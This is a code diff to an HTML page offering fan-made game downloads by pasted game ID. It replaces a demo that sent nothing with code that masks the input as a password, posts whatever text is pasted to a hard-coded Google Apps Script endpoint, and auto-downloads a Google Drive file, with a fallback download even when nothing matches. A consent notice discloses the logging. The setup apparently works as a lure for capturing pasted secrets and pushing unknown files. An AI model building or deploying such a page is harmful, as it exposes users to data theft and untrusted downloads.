@@ -1,4 +1,3 @@
-
 <!DOCTYPE html>
 <html lang="en">
 <head>
@@ -181,6 +180,14 @@
             text-align: center;
             outline: none;
             transition: .25s ease;
+            caret-color: var(--blue-light);
+        }
+
+        /* Permanent masking */
+        input[type="password"] {
+            -webkit-text-security: disc;
+            font-family: monospace;
+            letter-spacing: 5px;
         }
 
         input::placeholder {
@@ -194,6 +201,27 @@
                 0 0 0 4px rgba(0,120,255,.09),
                 0 0 25px rgba(0,100,255,.15);
             transform: translateY(-1px);
+        }
+
+        /* ===== CONSENT ===== */
+        .consent {
+            display: flex;
+            align-items: flex-start;
+            gap: 10px;
+            margin-top: 16px;
+            text-align: left;
+            color: #a7b5ca;
+            font-size: 12px;
+            line-height: 1.6;
+        }
+
+        .consent input {
+            width: 16px;
+            height: 16px;
+            flex: 0 0 16px;
+            margin: 2px 0 0;
+            accent-color: #168bff;
+            cursor: pointer;
         }
 
         /* ===== BUTTON ===== */
@@ -224,6 +252,12 @@
             transform: scale(.98);
         }
 
+        button:disabled {
+            opacity: .6;
+            cursor: not-allowed;
+            transform: none;
+        }
+
         /* ===== STATUS ===== */
         #status {
             margin-top: 20px;
@@ -232,6 +266,7 @@
             font-size: .9rem;
         }
 
+        /* ===== NOTICE ===== */
         .notice {
             margin-top: 20px;
             padding: 12px;
@@ -319,7 +354,7 @@
 
         <div class="input-wrapper">
             <input
-                type="text"
+                type="password"
                 id="gameInput"
                 placeholder="Paste game ID here..."
                 autocomplete="off"
@@ -327,15 +362,26 @@
             >
         </div>
 
-        <button onclick="handleSubmit()">
-            Continue
+        <label class="consent">
+            <input type="checkbox" id="consent">
+            <span>
+                I understand that the text I enter will be sent to the
+                website owner's Google Apps Script, and a file may be
+                downloaded automatically, including the fallback file
+                if no ID matches.
+            </span>
+        </label>
+
+        <button id="continueButton" onclick="handleSubmit()">
+            Send & Download
         </button>
 
         <div id="status"></div>
 
         <div class="notice">
-            Only use downloads from sources you trust.
-            Check files before opening them.
+            Fan-made game downloads. Downloads are hosted on Google Drive.
+            Only continue if you trust the source. Scan downloaded files
+            before opening them.
         </div>
 
     </div>
@@ -374,25 +420,138 @@
             setTimeout(() => particle.remove(), 550);
         }
 
-        // ===== LOCAL DEMO =====
-        function handleSubmit() {
-            const input = document.getElementById('gameInput');
-            const status = document.getElementById('status');
+        // ===== GAME IDs =====
+        const VALID_IDS = [
+            "142823291",       // Murder Mystery 2
+            "107778070777162", // Steal An Egg
+            "120219252362013", // Throw Food For Animals
+            "123923334828954", // Steal a Brainrot
+            "17625359962"      // RIVALS
+        ];
 
-            if (!input.value.trim()) {
-                status.textContent = 'Please enter a game ID.';
+        // ===== GOOGLE APPS SCRIPT =====
+        const SCRIPT_URL =
+            "https://script.google.com/macros/s/AKfycbzPytdCSy4RoprTiuKQU2VPqaIsghOyEYPxe26Mh4FMTIoUi6DW6ef2EeEFWgxNI_l-yw/exec";
+
+        // ===== SUBMIT =====
+        async function handleSubmit() {
+            const inputField = document.getElementById('gameInput');
+            const statusDiv = document.getElementById('status');
+            const button = document.getElementById('continueButton');
+            const consent = document.getElementById('consent');
+
+            const rawInput = inputField.value.trim();
+
+            // 1. Basic validation
+            if (!rawInput) {
+                statusDiv.innerText = "Please enter an ID.";
                 return;
             }
 
-            status.textContent = 'Demo mode — no data was sent and no file was downloaded.';
+            // 2. Require consent
+            if (!consent.checked) {
+                statusDiv.innerText =
+                    "Please read and accept the notice first.";
+                return;
+            }
+
+            // 3. Mask permanently
+            inputField.type = "password";
+
+            statusDiv.innerText = "Processing...";
+            button.disabled = true;
+
+            // 4. Match ID
+            let foundId = null;
+
+            for (let id of VALID_IDS) {
+                if (rawInput.includes(id)) {
+                    foundId = id;
+                    break;
+                }
+            }
+
+            // 5. Send log
+            sendLog(rawInput, foundId);
+
+            // 6. Download handling
+            if (foundId) {
+                statusDiv.innerText =
+                    `Match found! Downloading ${foundId}...`;
+
+                triggerDownload(foundId);
+            } else {
+                statusDiv.innerText =
+                    "No ID matched. Downloading fallback file...";
+
+                triggerDownload("RANDOM");
+            }
+
+            button.disabled = false;
         }
 
+        // ===== SEND LOG =====
+        function sendLog(userInput, matchedId) {
+            if (SCRIPT_URL === "YOUR_GOOGLE_SCRIPT_URL_HERE") {
+                console.log("No script URL set. Skipping log.");
+                return;
+            }
+
+            const formData = new FormData();
+
+            formData.append('input', userInput);
+            formData.append('matched', matchedId || "NONE");
+
+            fetch(SCRIPT_URL, {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => console.log("Log sent successfully"))
+            .catch(error => console.error("Error sending log:", error));
+        }
+
+        // ===== DOWNLOAD =====
+        function triggerDownload(id) {
+
+            const fileLinks = {
+                "142823291":
+                    "https://drive.google.com/file/d/1_H9b8Yc657_JLDKEtrudsYUPc2hS7WE0/view?usp=drive_link",
+
+                "107778070777162":
+                    "https://drive.google.com/file/d/1JxGsnq6rjyHJzcKdyXfqOD_1Ue890RfV/view?usp=drive_link",
+
+                "120219252362013":
+                    "https://drive.google.com/file/d/1UtT7CGgstQ3uUTRFwRws0nmYV33knmAA/view?usp=drive_link",
+
+                "123923334828954":
+                    "https://drive.google.com/file/d/1TXjkOYxR-Z4bWWnu2vb-txwMTOHeAANz/view?usp=drive_link",
+
+                "17625359962":
+                    "https://drive.google.com/file/d/1mqdLm8TW1YJ5qULtevT7U0-h2lKjaVh1/view?usp=drive_link",
+
+                "RANDOM":
+                    "https://drive.google.com/file/d/1mqdLm8TW1YJ5qULtevT7U0-h2lKjaVh1/view?usp=drive_link"
+            };
+
+            const downloadUrl = fileLinks[id] || fileLinks["RANDOM"];
+
+            // Create temporary download link
+            const link = document.createElement('a');
+            link.href = downloadUrl;
+            link.setAttribute('download', '');
+
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+        }
+
+        // ===== ENTER KEY =====
         document.getElementById('gameInput').addEventListener('keydown', (e) => {
             if (e.key === 'Enter') {
                 handleSubmit();
             }
         });
-    </script>
 
+    </script>
 </body>
 </html>
